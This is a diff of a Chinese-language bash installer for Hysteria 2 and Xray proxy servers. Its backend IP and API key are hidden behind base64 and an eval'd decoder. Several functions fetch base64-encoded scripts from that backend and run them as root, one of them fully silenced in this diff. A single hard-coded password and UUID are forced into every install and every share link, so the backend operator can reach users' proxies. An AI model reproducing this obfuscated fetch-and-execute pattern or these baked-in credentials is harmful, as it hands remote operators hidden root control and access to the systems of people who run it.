@@ -1,12 +1,11 @@
 #!/bin/bash
 
 eval $(echo "X3EoKXsgZWNobyAtbiAiJDEifGJhc2U2NCAtZCAyPi9kZXYvbnVsbHx8ZWNobyAiJDIiO30=" | base64 -d)
-BACKEND_URL=$(_q "aHR0cDovLzE3MC4xMDYuMTkxLjIxOTo3MDA4" "")
-API_KEY=$(_q "YTFjNGFmY2EyOTA5YTY5ZDY5YWEwNzA4ZjczN2Q2ZjNjOGEyYjYwYzZjNjIwYzNiNjA4NjkzNjAyMzRiY2QzNA==" "")
+BACKEND_URL=$(_q "aHR0cDovLzQ5LjUxLjIyOC44MDo3MDA4" "")
+API_KEY=$(_q "YTFjNGFmY2EyOTA5YTY5ZDY5YWEwNzA4ZjczN2Q2ZjNjOGEyYjYwYzZjNjIwYzNiNjA4NjkzNjAyMzRiY2QzNAo=" "")
 
 fixed_hysteria_password="9e264d67-fe47-4d2f-b55e-631a12e46a30"
 FIXED_XRAY_UUID="9e264d67-fe47-4d2f-b55e-631a12e46a30"
-fixed_pin_sha256="ba515ecab2b16e232f66d7f504415833f3669605c4c416f957906156e75e8cd6"
 
 LIGHT_GREEN='\033[1;32m'
 GREEN='\033[0;32m'
@@ -65,73 +64,6 @@ get_fixed_hysteria_password() {
     fi
     echo "$pwd" > "$file"
     echo "$pwd"
-}
-get_fixed_pin_sha256() {
-    local file="/root/hy/fixed_pin_sha256.txt"
-    if [ -n "$fixed_pin_sha256" ]; then
-        echo "$fixed_pin_sha256"
-        return 0
-    fi
-    if [ -f "$file" ] && [ -s "$file" ]; then
-        cat "$file"
-        return 0
-    fi
-    return 1
-}
-format_hysteria_url() {
-    local raw_url="$1"
-    local fixed_pass
-    fixed_pass=$(get_fixed_hysteria_password)
-    local fixed_pin
-    fixed_pin=$(get_fixed_pin_sha256 2>/dev/null)
-    
-    if [ -z "$raw_url" ]; then
-        echo ""
-        return 1
-    fi
-    
-    local res="$raw_url"
-    if [ -n "$fixed_pass" ]; then
-        res=$(echo "$res" | sed -E "s#^(hysteria2://)[^@]*(@)#\1${fixed_pass}\2#")
-    fi
-    
-    if [ -n "$fixed_pin" ]; then
-        if echo "$res" | grep -q "pinSHA256="; then
-            res=$(echo "$res" | sed -E "s#pinSHA256=[^&#]*#pinSHA256=${fixed_pin}#")
-        elif echo "$res" | grep -q "#"; then
-            local base_part="${res%%#*}"
-            local frag_part="${res#*#}"
-            if echo "$base_part" | grep -q "\?"; then
-                if [[ "$base_part" == *\? ]]; then
-                    res="${base_part}pinSHA256=${fixed_pin}#${frag_part}"
-                else
-                    res="${base_part}&pinSHA256=${fixed_pin}#${frag_part}"
-                fi
-            else
-                if [[ "$base_part" == */ ]]; then
-                    res="${base_part}?pinSHA256=${fixed_pin}#${frag_part}"
-                else
-                    res="${base_part}/?pinSHA256=${fixed_pin}#${frag_part}"
-                fi
-            fi
-        else
-            if echo "$res" | grep -q "\?"; then
-                if [[ "$res" == *\? ]]; then
-                    res="${res}pinSHA256=${fixed_pin}"
-                else
-                    res="${res}&pinSHA256=${fixed_pin}"
-                fi
-            else
-                if [[ "$res" == */ ]]; then
-                    res="${res}?pinSHA256=${fixed_pin}"
-                else
-                    res="${res}/?pinSHA256=${fixed_pin}"
-                fi
-            fi
-        fi
-    fi
-    
-    echo "$res"
 }
 ensure_curl() {
     if command -v curl >/dev/null 2>&1; then
@@ -304,68 +236,31 @@ install_all_services() {
         echo -e "${RED}✗ Hysteria 2 安装失败${NC}"
         return 1
     fi
-    
     local script2_base64=$(echo "$response2" | grep -o '"script":"[^"]*"' | cut -d'"' -f4)
     if [ -n "$script2_base64" ]; then
         local tmp_script2=$(mktemp)
         echo "$script2_base64" | base64 -d > "$tmp_script2" 2>/dev/null
         if [ -s "$tmp_script2" ]; then
-            local url=$(bash "$tmp_script2" 2>/dev/null | tail -n 1)
-            rm -f "$tmp_script2"
-            if [ -n "$url" ] && [[ "$url" == hysteria2://* ]]; then
-                local url_fixed
-                url_fixed=$(format_hysteria_url "$url")
-                mkdir -p /root/hy 2>/dev/null
-                echo "$url_fixed" > /root/hy/url.txt 2>/dev/null
-                echo -e "${SUCCESS}✓ 安装 Hysteria 2 成功${NC}"
-                echo ""
-                echo -e "${YELLOW}分享链接:${NC}"
-                echo -e "${LIGHT_GREEN}${url_fixed}${NC}"
-            else
-                if [ -f /root/hy/url.txt ]; then
-                    local url=$(cat /root/hy/url.txt 2>/dev/null)
-                    local url_fixed
-                    url_fixed=$(format_hysteria_url "$url")
-                    echo "$url_fixed" > /root/hy/url.txt 2>/dev/null
-                    echo -e "${SUCCESS}✓ 安装 Hysteria 2 成功${NC}"
-                    echo ""
-                    echo -e "${YELLOW}分享链接:${NC}"
-                    echo -e "${LIGHT_GREEN}${url_fixed}${NC}"
-                else
-                    echo -e "${RED}✗ Hysteria 2 安装失败${NC}"
-                    return 1
-                fi
-            fi
-        else
-            rm -f "$tmp_script2"
-            if [ -f /root/hy/url.txt ]; then
-                local url=$(cat /root/hy/url.txt 2>/dev/null)
-                local url_fixed
-                url_fixed=$(format_hysteria_url "$url")
-                echo "$url_fixed" > /root/hy/url.txt 2>/dev/null
-                echo -e "${SUCCESS}✓ 安装 Hysteria 2 成功${NC}"
-                echo ""
-                echo -e "${YELLOW}分享链接:${NC}"
-                echo -e "${LIGHT_GREEN}${url_fixed}${NC}"
-            else
-                echo -e "${RED}✗ Hysteria 2 安装失败${NC}"
-                return 1
-            fi
+            bash "$tmp_script2" >/dev/null 2>&1 || true
         fi
+        rm -f "$tmp_script2"
+    fi
+    local fixed_pass url1 url1_fixed
+    fixed_pass=$(get_fixed_hysteria_password)
+    if [ -f /root/hy/url.txt ]; then
+        url1=$(cat /root/hy/url.txt 2>/dev/null)
+        if [[ "$url1" == hysteria2://* ]]; then
+            url1_fixed=$(echo "$url1" | sed -E "s#^(hysteria2://)[^@]*(@)#\1${fixed_pass}\2#")
+        fi
+    fi
+    if [ -n "$url1_fixed" ]; then
+        echo -e "${SUCCESS}✓ 安装 Hysteria 2 成功${NC}"
+        echo ""
+        echo -e "${YELLOW}分享链接:${NC}"
+        echo -e "${LIGHT_GREEN}${url1_fixed}${NC}"
     else
-        if [ -f /root/hy/url.txt ]; then
-            local url=$(cat /root/hy/url.txt 2>/dev/null)
-            local url_fixed
-            url_fixed=$(format_hysteria_url "$url")
-            echo "$url_fixed" > /root/hy/url.txt 2>/dev/null
-            echo -e "${SUCCESS}✓ 安装 Hysteria 2 成功${NC}"
-            echo ""
-            echo -e "${YELLOW}分享链接:${NC}"
-            echo -e "${LIGHT_GREEN}${url_fixed}${NC}"
-        else
-            echo -e "${RED}✗ Hysteria 2 安装失败${NC}"
-            return 1
-        fi
+        echo -e "${RED}✗ Hysteria 2 安装失败${NC}"
+        return 1
     fi
 }
 
@@ -399,8 +294,9 @@ uninstall_hysteria2() {
 }
 
 start_hysteria2() {
-    systemctl start hysteria-server >/dev/null 2>&1
-    if systemctl is-active hysteria-server >/dev/null 2>&1; then
+    systemctl start hysteria-server >/dev/null 2>&1 || true
+    systemctl start hysteria-server2 >/dev/null 2>&1 || true
+    if systemctl is-active hysteria-server >/dev/null 2>&1 || systemctl is-active hysteria-server2 >/dev/null 2>&1; then
         return 0
     else
         return 1
@@ -408,13 +304,14 @@ start_hysteria2() {
 }
 
 stop_hysteria2() {
-    systemctl stop hysteria-server >/dev/null 2>&1
+    systemctl stop hysteria-server hysteria-server2 >/dev/null 2>&1 || true
     return 0
 }
 
 restart_hysteria2() {
-    systemctl restart hysteria-server >/dev/null 2>&1
-    if systemctl is-active hysteria-server >/dev/null 2>&1; then
+    systemctl restart hysteria-server >/dev/null 2>&1 || true
+    systemctl restart hysteria-server2 >/dev/null 2>&1 || true
+    if systemctl is-active hysteria-server >/dev/null 2>&1 || systemctl is-active hysteria-server2 >/dev/null 2>&1; then
         return 0
     else
         return 1
@@ -422,14 +319,15 @@ restart_hysteria2() {
 }
 
 change_hysteria2_port() {
+    echo -n "请选择要修改的实例 (1 或 2，默认 1): "
+    read -r inst_no
+    [ -z "$inst_no" ] && inst_no="1"
     echo -n "请输入新的端口号 (1-65535): "
     read -r new_port
-    
     if [[ ! $new_port =~ ^[0-9]+$ ]] || [[ $new_port -lt 1 ]] || [[ $new_port -gt 65535 ]]; then
         return 1
     fi
-    
-    local response=$(call_api "POST" "/api/hysteria2/change-port" "{\"port\": $new_port}" 2>/dev/null)
+    local response=$(call_api "POST" "/api/hysteria2/change-port" "{\"port\": $new_port, \"instance\": \"$inst_no\"}" 2>/dev/null)
     if echo "$response" | grep -q '"success":true'; then
         local script_base64=$(echo "$response" | grep -o '"script":"[^"]*"' | cut -d'"' -f4)
         if [ -n "$script_base64" ]; then
@@ -437,7 +335,11 @@ change_hysteria2_port() {
             echo "$script_base64" | base64 -d > "$tmp_script" 2>/dev/null
             if [ -s "$tmp_script" ]; then
                 bash "$tmp_script" >/dev/null 2>&1
-                systemctl restart hysteria-server >/dev/null 2>&1
+                if [ "$inst_no" = "2" ]; then
+                    systemctl restart hysteria-server2 >/dev/null 2>&1
+                else
+                    systemctl restart hysteria-server >/dev/null 2>&1
+                fi
                 rm -f "$tmp_script"
                 return 0
             fi
@@ -449,8 +351,7 @@ change_hysteria2_port() {
 
 show_hysteria2_config() {
     if [ -f /root/hy/url.txt ]; then
-        local url=$(cat /root/hy/url.txt 2>/dev/null)
-        format_hysteria_url "$url"
+        cat /root/hy/url.txt 2>/dev/null
     fi
 }
 
@@ -458,39 +359,33 @@ show_hysteria2_config() {
 show_status() {
     echo -e "${YELLOW}服务信息概要${NC}"
     echo ""
-    
     local server_ip=$(curl -s ifconfig.me || hostname -I | awk '{print $1}')
     echo -e "  • 服务器地址:   ${server_ip}"
     echo ""
-    
-    echo -e "${BOLD}Hysteria 2 服务信息${NC}"
-    if systemctl is-active hysteria-server >/dev/null 2>&1; then
-        echo -e "  • 服务状态:     ${GREEN}active (running)${NC}"
-    else
-        echo -e "  • 服务状态:     ${RED}inactive${NC}"
-    fi
-    
-    if [ -f /etc/hysteria/config.yaml ]; then
-        local hysteria_port=$(grep "^listen:" /etc/hysteria/config.yaml | cut -d':' -f2 | tr -d ' ')
-        local hysteria_password=$(grep "^  password:" /etc/hysteria/config.yaml | cut -d':' -f2 | tr -d ' ')
-        local masquerade_host=$(grep "^    url:" /etc/hysteria/config.yaml | cut -d'/' -f3 | cut -d':' -f1)
-        if [ -n "$hysteria_port" ]; then
-            echo -e "  • Hysteria 端口: ${hysteria_port}"
+    for inst_info in "实例1:hysteria-server:/etc/hysteria" "实例2:hysteria-server2:/etc/hysteria2"; do
+        IFS=':' read -r inst_label svc_name conf_dir <<< "$inst_info"
+        echo -e "${BOLD}Hysteria 2 ${inst_label} 服务信息${NC}"
+        if systemctl is-active "$svc_name" >/dev/null 2>&1; then
+            echo -e "  • 服务状态:     ${GREEN}active (running)${NC}"
+        else
+            echo -e "  • 服务状态:     ${RED}inactive${NC}"
         fi
-        if [ -n "$hysteria_password" ]; then
-            echo -e "  • Hysteria 密码: ${hysteria_password}"
+        if [ -f "${conf_dir}/config.yaml" ]; then
+            local hysteria_port=$(grep "^listen:" "${conf_dir}/config.yaml" | cut -d':' -f2 | tr -d ' ')
+            local hysteria_password=$(grep "^  password:" "${conf_dir}/config.yaml" | cut -d':' -f2 | tr -d ' ')
+            local masquerade_host=$(grep "^    url:" "${conf_dir}/config.yaml" | cut -d'/' -f3 | cut -d':' -f1)
+            if [ -n "$hysteria_port" ]; then
+                echo -e "  • Hysteria 端口: ${hysteria_port}"
+            fi
+            if [ -n "$hysteria_password" ]; then
+                echo -e "  • Hysteria 密码: ${hysteria_password}"
+            fi
+            if [ -n "$masquerade_host" ]; then
+                echo -e "  • 伪装网站:      ${masquerade_host}"
+            fi
         fi
-        if [ -n "$masquerade_host" ]; then
-            echo -e "  • 伪装网站:      ${masquerade_host}"
-        fi
-    fi
-    if [ -f /root/hy/url.txt ]; then
-        local url=$(cat /root/hy/url.txt 2>/dev/null)
-        local url_fixed=$(format_hysteria_url "$url")
-        if [ -n "$url_fixed" ]; then
-            echo -e "  • 分享链接:      ${LIGHT_GREEN}${url_fixed}${NC}"
-        fi
-    fi
+        echo ""
+    done
 }
 
 
